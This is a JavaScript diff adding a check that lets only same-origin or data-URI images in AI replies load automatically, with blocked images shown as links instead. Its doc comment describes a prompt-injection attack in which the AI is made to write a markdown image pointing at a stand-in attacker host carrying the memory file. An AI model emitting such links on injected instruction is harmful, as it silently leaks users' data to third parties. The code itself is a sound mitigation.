@@ -369,3 +369,74 @@ export function imageName(src, index, mime = "")
 
     return `image-${index}.${extension}`;
 }
+
+/**
+ * May an image in an AI reply load by itself?
+ *
+ * Only a `data:image/` URI, or an http(s) URL on the page's own origin (relative or absolute). Anything else could
+ * send data to a third party as soon as the reply is shown: a prompt injection can make the AI write
+ * `![](https://evil.example/?d=<the memory file>)`.
+ *
+ * @param   {string}      src     The image's URL, as written.
+ * @param   {string}      base    The URL relative URLs resolve against (`document.baseURI`).
+ * @param   {string|null} origin  The page's origin (`window.location.origin`); default: the origin of `base`.
+ * @returns {boolean}
+ */
+export function isSafeImageSource(src, base, origin = null)
+{
+    const value = typeof src === "string" ? src.trim() : "";
+
+    if (value === "")
+    {
+        return false;
+    }
+
+    if (/^data:image\//i.test(value))
+    {
+        return true;
+    }
+
+    try
+    {
+        const url = new URL(value, base);
+
+        return (url.protocol === "http:" || url.protocol === "https:")
+               && url.origin === (origin ?? new URL(base).origin);
+    }
+    catch (e)
+    {
+        return false;
+    }
+}
+
+/**
+ * What an image which may not load becomes: a link to it, with its alternative text or its URL as the text.
+ *
+ * @param   {string} src   The image's URL, as written.
+ * @param   {string} alt   The image's alternative text.
+ * @param   {string} base  The URL relative URLs resolve against (`document.baseURI`).
+ * @returns {{href: (string|null), text: string}}  `href` is null when the URL is not an http(s) one; then only the
+ *                                                  text is shown.
+ */
+export function imageLink(src, alt, base)
+{
+    const value = typeof src === "string" ? src.trim() : "";
+    const label = typeof alt === "string" ? alt.trim() : "";
+    let href    = null;
+
+    try
+    {
+        const url = new URL(value === "" ? "about:blank" : value, base);
+
+        if (url.protocol === "http:" || url.protocol === "https:")
+        {
+            href = url.href;
+        }
+    }
+    catch (e)
+    {
+        // Not a URL: text only.
+    }
+
+    return {href, text: label || href || value};
+}
